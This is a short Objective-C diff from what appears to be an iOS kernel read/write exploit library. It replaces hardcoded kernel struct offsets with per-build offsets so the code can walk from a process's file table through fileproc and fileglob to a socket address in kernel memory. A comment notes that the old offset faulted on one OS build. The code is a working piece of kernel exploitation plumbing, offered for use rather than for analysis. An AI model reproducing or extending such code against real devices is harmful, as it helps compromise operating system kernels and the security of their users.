@@ -1,4 +1,5 @@
 #import "krw_internal.h"
+#import "offsets.h"
 
 #import <errno.h>
 #import <limits.h>
@@ -452,14 +453,18 @@ typedef struct {
 
             uint64_t fileTable = 0, fileproc = 0, fileglob = 0;
             uint64_t slot = 0;
-            if (!readPointer(selfProc + 0xf8, &fileTable,
+            // proc->p_fd / fileproc->fp_glob / fileglob->fg_data come from the
+            // profile-driven offsets, not constants: p_fd is 0xd0 on 24B119 but
+            // was hardcoded 0xf8, which walked into __DATA_CONST and faulted the
+            // physical-aperture copyio. offsets_init() runs before krw_init.
+            if (!readPointer(selfProc + off_proc_p_fd, &fileTable,
                              @"process file table") ||
                 __builtin_mul_overflow((uint64_t)fds[1], 8ULL, &slot) ||
                 __builtin_add_overflow(fileTable, slot, &slot) ||
                 !readPointer(slot, &fileproc, @"receive fileproc") ||
-                !readPointer(fileproc + 0x10, &fileglob,
+                !readPointer(fileproc + off_fileproc_fp_glob, &fileglob,
                              @"receive fileglob") ||
-                !readPointer(fileglob + 0x38, &socketAddress,
+                !readPointer(fileglob + off_fileglob_fg_data, &socketAddress,
                              @"receive socket")) {
                 failure = failure ?: @"receive descriptor chain is invalid";
                 break;
